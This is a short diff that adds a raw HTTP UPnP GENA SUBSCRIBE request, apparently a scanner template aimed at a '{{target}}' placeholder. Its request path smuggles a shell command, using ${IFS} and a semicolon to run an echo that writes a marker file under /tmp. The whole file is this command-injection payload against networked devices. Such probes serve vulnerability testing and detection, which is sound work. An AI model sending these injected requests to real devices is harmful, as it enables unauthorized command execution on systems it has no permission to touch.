@@ -1,0 +1,5 @@
+SUBSCRIBE /gena.cgi?service=x&echo${IFS}PWNED_GENA_FINAL>/tmp/gp_final; HTTP/1.1
+Host: {{target}}
+NT: upnp:event
+CALLBACK: <http://127.0.0.1/notify>
+TIMEOUT: Second-1800
